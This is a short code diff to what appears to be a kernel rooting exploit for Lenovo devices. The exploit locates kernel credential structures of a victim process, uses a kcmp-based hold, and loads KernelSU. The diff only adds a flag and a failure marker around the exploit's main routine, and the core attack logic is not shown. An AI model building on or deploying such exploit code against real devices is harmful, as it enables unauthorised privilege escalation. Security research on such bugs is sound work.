@@ -1032,7 +1032,12 @@ static unsigned long long find_cred_text(pid_t victim)
 int ksu_materialize(void);
 int ksu_finish(void);
 int ksu_load_module_child(void);
+void lenovo_mark_parked(void);
 extern unsigned long long g_slide;
+
+/* Set once a kcmp hold succeeded and the victim is being used.  Any later
+ * failure is fatal for this boot and is marked via CVE_PARKED_FILE. */
+static int g_kcmp_armed;
 
 static void capcheck(void)
 {
@@ -1633,6 +1638,7 @@ static int exploit_main(int argc, char **argv)
                 continue;
             }
         }
+        g_kcmp_armed = 1;
         if (getenv("TEXTDUMP")) {
             FILE *tf;
             char tl[1024];
@@ -2420,8 +2426,11 @@ int main(int argc, char **argv)
     lenovo_profile_init();
     int r = exploit_main(argc, argv);
 
-    if (r != 0)
+    if (r != 0) {
+        if (g_kcmp_armed)
+            lenovo_mark_parked();
         printf("ROOT FAIL\n");
+    }
     fflush(stdout);
     return r;
 }
